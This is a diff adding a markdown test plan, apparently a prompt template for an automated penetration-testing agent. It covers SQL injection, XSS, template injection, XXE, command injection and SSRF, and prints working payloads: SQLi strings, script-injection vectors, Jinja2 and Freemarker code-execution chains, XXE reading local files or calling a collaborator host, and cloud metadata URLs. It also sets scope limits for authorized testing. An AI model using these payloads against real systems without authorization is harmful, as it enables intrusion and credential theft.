@@ -1,0 +1,107 @@
+## Phase 1: Input Surface Mapping
+### Objective
+Map every parameter that accepts user input across all endpoints
+### Test Cases
+1. For each endpoint, identify: query params, body fields, headers, path params
+2. Classify each input: string, numeric, date, file, JSON, XML
+3. Send a canary value ("ARTEX_PROBE_1") in each — track where it reflects
+4. Any input that reflects in response body/headers = potential injection point
+### Skills
+Invoke: hunt-sqli, hunt-xss, hunt-api-misconfig, hunt-auth-bypass, hunt-misc
+
+## Phase 2: SQL Injection (Error-Based)
+### Objective
+Find SQL injection via error-based detection
+### Test Cases
+1. For each string input: append ' (single quote) — check for SQL error
+2. For each numeric input: append OR 1=1 — check for different response
+3. Test: ' OR '1'='1, ' UNION SELECT NULL--, 1; SELECT 1--, ' AND 1=CONVERT(int,'a')--
+4. Watch for: SQL syntax error, database error, ORM exception in response
+5. Test in: search fields, filter parameters, sort/order parameters, ID fields
+### Skills
+Invoke: hunt-sqli, hunt-api-misconfig, hunt-auth-bypass, hunt-misc, hunt-rce
+
+## Phase 3: SQL Injection (Blind / Time-Based)
+### Objective
+Find blind SQLi where errors are suppressed
+### Test Cases
+1. Time-based: ' OR SLEEP(5)-- (MySQL), ' OR pg_sleep(5)-- (Postgres),
+   ' WAITFOR DELAY '0:0:5'-- (MSSQL)
+2. Boolean-based: ' AND 1=1-- vs ' AND 1=2-- (compare response diff)
+3. Conditional time: ' AND IF(1=1, SLEEP(5), 0)--
+4. Test in: JSON body fields, search params, date range fields
+5. Measure response time delta >4s = confirmed time-based SQLi
+### Skills
+Invoke: hunt-sqli, hunt-api-misconfig, hunt-auth-bypass, hunt-misc, hunt-rce
+
+## Phase 4: XSS — Reflected (if HTML responses exist)
+### Objective
+Find reflected XSS in any endpoint returning HTML
+### Test Cases
+1. Find endpoints returning Content-Type: text/html
+2. Inject: <script>alert(1)</script> in every reflectable parameter
+3. If angle brackets filtered: test event handlers — " onmouseover="alert(1)
+4. If quotes filtered: test template literals — ${alert(1)}
+5. Test in: search results, error messages, 404 pages, redirect params
+6. Skip for pure JSON APIs — no rendering context = no XSS
+### Skills
+Invoke: hunt-xss, hunt-dom, hunt-api-misconfig, hunt-auth-bypass, hunt-misc
+
+## Phase 5: XSS — Stored
+### Objective
+Find stored XSS via persistent user input
+### Test Cases
+1. Identify every field that persists and renders to other users
+2. Fields: username, profile bio, comments, ticket descriptions, file names
+3. Inject payloads in each, then view as a different user
+4. Payload: <img src=x onerror=alert(document.domain)>
+5. If CSP blocks: test CSP bypass (unsafe-inline, whitelisted CDN)
+### Skills
+Invoke: hunt-xss, hunt-dom, hunt-auth-bypass, hunt-api-misconfig, hunt-misc
+
+## Phase 6: Server-Side Template Injection (SSTI)
+### Objective
+Find template injection in server-rendered responses
+### Test Cases
+1. Probe: {{7*7}} (Jinja2/Twig), ${7*7} (Freemarker), <%= 7*7 %> (ERB/EJS)
+2. If 49 appears in response = template engine processing input
+3. Test in: email templates, PDF generation, report export, notification text
+4. Escalation if confirmed:
+   - Jinja2: {{config.items()}} → {{''.__class__.__mro__[1].__subclasses__()}}
+   - Freemarker: ${"freemarker.template.utility.Execute"?new()("id")}
+### Skills
+Invoke: hunt-ssti, hunt-rce, hunt-api-misconfig, hunt-auth-bypass, hunt-misc
+
+## Phase 7: XXE (XML External Entity)
+### Objective
+Find XXE in any endpoint accepting XML input
+### Test Cases
+1. Find endpoints accepting XML (Content-Type: application/xml, text/xml)
+2. Also test JSON endpoints with XML content type (content-type confusion)
+3. Basic XXE: <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hostname">]>
+4. SSRF via XXE: <!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://COLLABORATOR/">]>
+5. Test on: file upload, import, SOAP, RSS feeds, SVG upload
+### Skills
+Invoke: hunt-xxe, hunt-ssrf, hunt-file-upload, hunt-auth-bypass, hunt-misc
+
+## Phase 8: Command Injection & SSRF
+### Objective
+Find OS command injection and SSRF vectors
+### Test Cases
+1. Command injection: test params with ; id, | id, `id`, $(id)
+2. Focus on: filename params, URL params, host/IP params, DNS lookup fields
+3. SSRF: test URL/host params with internal addresses (127.0.0.1, 169.254.169.254)
+4. SSRF: test with collaborator domain for OOB detection
+5. Cloud metadata: http://169.254.169.254/latest/meta-data/ (AWS)
+### Skills
+Invoke: hunt-rce, hunt-ssrf, hunt-api-misconfig, hunt-auth-bypass, hunt-misc
+
+---
+
+## Constraints
+1. Use ONLY provided test accounts — no other accounts
+2. All traffic through proxy {{PROXY}}
+3. Rate limit: <={{RATE_LIMIT}} req/s, use wait_for_lease()
+4. Report findings immediately with report_finding()
+5. Record coverage with record_coverage after each phase
+6. {{CONSTRAINTS}}
